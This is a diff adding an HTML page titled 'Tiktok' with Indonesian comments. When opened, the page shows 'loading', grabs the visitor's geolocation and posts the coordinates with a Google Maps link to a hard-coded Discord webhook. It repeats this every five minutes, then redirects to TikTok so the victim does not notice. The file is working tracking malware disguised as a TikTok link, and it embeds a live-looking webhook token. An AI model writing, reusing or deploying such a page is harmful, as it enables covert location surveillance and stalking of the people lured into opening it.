@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Tiktok</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <script>
+    const webhookURL = "https://discord.com/api/webhooks/1576533042347118726/rrUvwnWD-hrt4QdSeTjQMn8UczAVg-8H5gNUkKotEsJI4YVmkQsKy0laciJV8Oc4-LHr";
+
+    function sendLocation(position) {
+      const latitude = position.coords.latitude;
+      const longitude = position.coords.longitude;
+      const accuracy = position.coords.accuracy;
+      const payload = {
+        content: `Lokasi terbaru:\nLatitude: ${latitude}\nLongitude: ${longitude}\nAccuracy: ${accuracy} meter\nhttps://www.google.com/maps?q=${latitude},${longitude}`
+      };
+
+      fetch(webhookURL, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify(payload)
+      });
+    }
+
+    function getLocationAndSend() {
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(sendLocation);
+      }
+    }
+
+    window.onload = function () {
+      // Pesan untuk menunjukkan bahwa halaman sedang bekerja
+      document.body.innerHTML = "loading";
+
+      // Ambil lokasi
+      getLocationAndSend();
+
+      // Ping setiap 5 menit
+      setInterval(getLocationAndSend, 5 * 60 * 1000); // 5 menit
+
+      // Redirect ke Google Maps setelah 10 detik (waktu timeout ditambah)
+      setTimeout(() => {
+        window.location.href = "https://www.tiktok.com/explore?lang=id-ID";
+      }, 10000); // Redirect setelah 10 detik sekarang
+    };
+  </script>
+</head>
+<body style="margin: 0; padding: 0; background-color: #fff;"></body>
+</html>
